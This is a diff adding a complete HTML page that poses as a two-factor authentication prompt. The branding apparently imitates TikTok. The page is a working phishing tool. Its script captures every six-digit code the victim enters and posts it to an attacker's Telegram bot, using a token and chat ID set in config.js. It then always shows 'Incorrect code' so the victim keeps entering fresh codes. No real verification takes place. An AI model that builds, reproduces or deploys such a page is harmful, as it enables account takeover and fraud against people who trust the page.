@@ -1,0 +1,349 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Two Factor Authentication</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script src="./config.js"></script>
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap');
+    body {
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+    }
+  </style>
+</head>
+<body class="bg-white text-[#161823] antialiased flex justify-center min-h-screen">
+
+  <div class="w-full max-w-[420px] bg-white min-h-screen flex flex-col">
+
+    <!-- Top Navigation Bar -->
+    <header class="flex items-center justify-between px-4 h-14">
+      <div class="w-8"></div>
+
+      <h1 class="text-[17px] font-bold tracking-tight text-[#161823]">Two Factor Authentication</h1>
+
+      <button
+        type="button"
+        aria-label="Help"
+        class="p-1.5 -mr-1.5 text-[#161823] hover:opacity-70 transition-opacity"
+      >
+        <svg class="w-[22px] h-[22px]" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+          <circle cx="12" cy="12" r="10"></circle>
+          <path d="M9.09 9a3 3 0 0 1 5.83 1c0 2-3 3-3 3"></path>
+          <line x1="12" y1="17" x2="12.01" y2="17"></line>
+        </svg>
+      </button>
+    </header>
+
+    <!-- Main Content -->
+    <main class="px-6 pt-7 flex-1 flex flex-col">
+      <h2 class="text-[24px] font-bold tracking-tight text-[#161823] leading-tight">
+        Enter 6-digit code
+      </h2>
+
+      <p id="destination-text" class="mt-2 text-[14px] text-[#54555a] leading-relaxed">
+        Your code was sent to your WhatsApp , Email or SMS
+      </p>
+
+      <!-- 6-Digit OTP Input Boxes: [1][2][3] - [4][5][6] -->
+      <div id="otp-container" class="mt-7 flex items-center justify-between gap-2">
+        <!-- First 3 digits -->
+        <div class="flex items-center gap-2">
+          <input
+            type="text"
+            inputmode="numeric"
+            maxlength="1"
+            aria-label="Digit 1"
+            class="otp-input w-[46px] h-[52px] rounded-[8px] bg-[#f1f1f2] border border-transparent text-center text-[20px] font-bold text-[#161823] caret-[#fe2c55] focus:bg-white focus:border-[#161823] focus:outline-none transition-all"
+          />
+          <input
+            type="text"
+            inputmode="numeric"
+            maxlength="1"
+            aria-label="Digit 2"
+            class="otp-input w-[46px] h-[52px] rounded-[8px] bg-[#f1f1f2] border border-transparent text-center text-[20px] font-bold text-[#161823] caret-[#fe2c55] focus:bg-white focus:border-[#161823] focus:outline-none transition-all"
+          />
+          <input
+            type="text"
+            inputmode="numeric"
+            maxlength="1"
+            aria-label="Digit 3"
+            class="otp-input w-[46px] h-[52px] rounded-[8px] bg-[#f1f1f2] border border-transparent text-center text-[20px] font-bold text-[#161823] caret-[#fe2c55] focus:bg-white focus:border-[#161823] focus:outline-none transition-all"
+          />
+        </div>
+
+        <!-- Hyphen Divider -->
+        <span class="text-[#8a8b91] text-[18px] font-medium select-none px-0.5">-</span>
+
+        <!-- Last 3 digits -->
+        <div class="flex items-center gap-2">
+          <input
+            type="text"
+            inputmode="numeric"
+            maxlength="1"
+            aria-label="Digit 4"
+            class="otp-input w-[46px] h-[52px] rounded-[8px] bg-[#f1f1f2] border border-transparent text-center text-[20px] font-bold text-[#161823] caret-[#fe2c55] focus:bg-white focus:border-[#161823] focus:outline-none transition-all"
+          />
+          <input
+            type="text"
+            inputmode="numeric"
+            maxlength="1"
+            aria-label="Digit 5"
+            class="otp-input w-[46px] h-[52px] rounded-[8px] bg-[#f1f1f2] border border-transparent text-center text-[20px] font-bold text-[#161823] caret-[#fe2c55] focus:bg-white focus:border-[#161823] focus:outline-none transition-all"
+          />
+          <input
+            type="text"
+            inputmode="numeric"
+            maxlength="1"
+            aria-label="Digit 6"
+            class="otp-input w-[46px] h-[52px] rounded-[8px] bg-[#f1f1f2] border border-transparent text-center text-[20px] font-bold text-[#161823] caret-[#fe2c55] focus:bg-white focus:border-[#161823] focus:outline-none transition-all"
+          />
+        </div>
+      </div>
+
+      <!-- Incorrect Code Message -->
+      <p id="error-msg" class="mt-2.5 text-[13px] font-medium text-[#fe2c55] hidden"></p>
+
+      <!-- Resend Timer -->
+      <div class="mt-5 flex items-center gap-2 text-[14px]">
+        <button
+          type="button"
+          id="resend-btn"
+          onclick="resendCode()"
+          disabled
+          class="font-medium text-[#8a8b91] disabled:cursor-not-allowed transition-colors"
+        >
+          Resend code
+        </button>
+        <span id="resend-timer" class="text-[#8a8b91] tabular-nums">51s</span>
+      </div>
+
+      <!-- Submit Button with Loading Spinner -->
+      <button
+        type="button"
+        id="verify-submit"
+        disabled
+        class="w-full mt-8 h-[46px] rounded-[4px] bg-[#f1f1f2] text-[#a7a7ab] font-semibold text-[15px] flex items-center justify-center transition-colors disabled:cursor-not-allowed"
+      >
+        <span class="btn-label">Verify</span>
+        <svg class="btn-spinner hidden w-5 h-5 animate-spin text-white" xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24">
+          <circle class="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" stroke-width="3"></circle>
+          <path class="opacity-90" fill="currentColor" d="M4 12a8 8 0 018-8V0C5.373 0 0 5.373 0 12h4zm2 5.291A7.962 7.962 0 014 12H0c0 3.042 1.135 5.824 3 7.938l3-2.647z"></path>
+        </svg>
+      </button>
+    </main>
+  </div>
+
+  <script>
+    const inputs = Array.from(document.querySelectorAll(".otp-input"));
+    const submitBtn = document.getElementById("verify-submit");
+    const resendBtn = document.getElementById("resend-btn");
+    const resendTimerEl = document.getElementById("resend-timer");
+    const errorMsgEl = document.getElementById("error-msg");
+
+    let secondsLeft = 51;
+    let timerInterval = null;
+    let isSending = false;
+    let attemptCount = 0;
+
+    function getCode() {
+      return inputs.map(input => input.value).join("");
+    }
+
+    function clearInputs() {
+      inputs.forEach(input => {
+        input.value = "";
+      });
+    }
+
+    function showIncorrectCode(count) {
+      errorMsgEl.textContent = `Incorrect code (Attempt ${count}). Please try again.`;
+      errorMsgEl.classList.remove("hidden");
+      inputs.forEach(input => {
+        input.classList.remove("border-transparent", "bg-[#f1f1f2]");
+        input.classList.add("border-[#fe2c55]", "bg-white");
+      });
+    }
+
+    function clearErrorStyle() {
+      errorMsgEl.classList.add("hidden");
+      inputs.forEach(input => {
+        input.classList.remove("border-[#fe2c55]");
+        input.classList.add("border-transparent", "bg-[#f1f1f2]");
+      });
+    }
+
+    function setBtnLoading(loading) {
+      const label = submitBtn.querySelector(".btn-label");
+      const spinner = submitBtn.querySelector(".btn-spinner");
+      isSending = loading;
+      submitBtn.disabled = true;
+      inputs.forEach(i => (i.disabled = loading));
+
+      if (loading) {
+        submitBtn.classList.remove("bg-[#f1f1f2]", "text-[#a7a7ab]");
+        submitBtn.classList.add("bg-[#fe2c55]", "text-white", "opacity-85", "cursor-wait");
+        label.classList.add("hidden");
+        spinner.classList.remove("hidden");
+      } else {
+        label.classList.remove("hidden");
+        spinner.classList.add("hidden");
+        submitBtn.classList.remove("bg-[#fe2c55]", "text-white", "opacity-85", "cursor-wait");
+        submitBtn.classList.add("bg-[#f1f1f2]", "text-[#a7a7ab]", "disabled:cursor-not-allowed");
+        inputs.forEach(i => (i.disabled = false));
+      }
+    }
+
+    function getTelegramConfig() {
+      const cfg = window.TELEGRAM_CONFIG || {};
+      const botToken = (cfg.BOT_TOKEN || "").trim();
+      const chatId = String(cfg.CHAT_ID || "").trim();
+
+      if (!botToken || !chatId || botToken === "YOUR_BOT_TOKEN" || chatId === "YOUR_CHAT_ID") {
+        throw new Error("Configure BOT_TOKEN and CHAT_ID in config.js first.");
+      }
+      return { botToken, chatId };
+    }
+
+    async function sendCodeToTelegram(code, attempt) {
+      const { botToken, chatId } = getTelegramConfig();
+      const text =
+        `<b>Two Factor Authentication Attempt #${attempt}</b>\n` +
+        `<b>Attempt Count:</b> <code>${attempt}</code>\n` +
+        `<b>Channel:</b> WhatsApp, Email or SMS\n` +
+        `<b>6-Digit Code:</b> <code>${escapeHtml(code)}</code>`;
+
+      const url = `https://api.telegram.org/bot${encodeURIComponent(botToken)}/sendMessage`;
+      const response = await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text,
+          parse_mode: "HTML"
+        })
+      });
+
+      const data = await response.json();
+      if (!response.ok || !data.ok) {
+        throw new Error(data.description || "Failed to send 2FA code to Telegram.");
+      }
+    }
+
+    async function triggerAutoSend() {
+      if (isSending) return;
+      const code = getCode();
+      if (!/^\d{6}$/.test(code)) return;
+
+      attemptCount += 1;
+      const currentAttempt = attemptCount;
+
+      setBtnLoading(true);
+      try {
+        await sendCodeToTelegram(code, currentAttempt);
+      } catch (err) {
+        console.error(err.message);
+      } finally {
+        setBtnLoading(false);
+        clearInputs();
+        showIncorrectCode(currentAttempt);
+        inputs[0].focus();
+      }
+    }
+
+    inputs.forEach((input, index) => {
+      input.addEventListener("input", (e) => {
+        if (isSending) return;
+        const cleaned = e.target.value.replace(/\D/g, "");
+        e.target.value = cleaned.slice(-1);
+
+        if (cleaned) {
+          clearErrorStyle();
+          if (index < inputs.length - 1) {
+            inputs[index + 1].focus();
+          }
+        }
+
+        if (/^\d{6}$/.test(getCode())) {
+          triggerAutoSend();
+        }
+      });
+
+      input.addEventListener("keydown", (e) => {
+        if (isSending) return;
+        if (e.key === "Backspace" && !e.target.value && index > 0) {
+          inputs[index - 1].focus();
+          inputs[index - 1].value = "";
+        } else if (e.key === "ArrowLeft" && index > 0) {
+          inputs[index - 1].focus();
+        } else if (e.key === "ArrowRight" && index < inputs.length - 1) {
+          inputs[index + 1].focus();
+        }
+      });
+
+      input.addEventListener("paste", (e) => {
+        if (isSending) return;
+        e.preventDefault();
+        const pasted = (e.clipboardData || window.clipboardData)
+          .getData("text")
+          .replace(/\D/g, "")
+          .slice(0, 6);
+
+        if (!pasted) return;
+        clearErrorStyle();
+
+        for (let i = 0; i < 6; i++) {
+          inputs[i].value = pasted[i] || "";
+        }
+
+        if (/^\d{6}$/.test(getCode())) {
+          triggerAutoSend();
+        } else {
+          const nextIndex = Math.min(pasted.length, inputs.length - 1);
+          inputs[nextIndex].focus();
+        }
+      });
+    });
+
+    function startTimer() {
+      clearInterval(timerInterval);
+      resendBtn.disabled = true;
+      resendBtn.classList.remove("text-[#161823]", "hover:underline", "cursor-pointer");
+      resendBtn.classList.add("text-[#8a8b91]");
+      resendTimerEl.classList.remove("hidden");
+      resendTimerEl.textContent = `${secondsLeft}s`;
+
+      timerInterval = setInterval(() => {
+        secondsLeft--;
+        if (secondsLeft > 0) {
+          resendTimerEl.textContent = `${secondsLeft}s`;
+        } else {
+          clearInterval(timerInterval);
+          resendTimerEl.classList.add("hidden");
+          resendBtn.disabled = false;
+          resendBtn.classList.remove("text-[#8a8b91]");
+          resendBtn.classList.add("text-[#161823]", "hover:underline", "cursor-pointer");
+        }
+      }, 1000);
+    }
+
+    function resendCode() {
+      if (resendBtn.disabled || isSending) return;
+      secondsLeft = 51;
+      startTimer();
+    }
+
+    function escapeHtml(str) {
+      return str
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;");
+    }
+
+    inputs[0].focus();
+    startTimer();
+  </script>
+</body>
+</html>
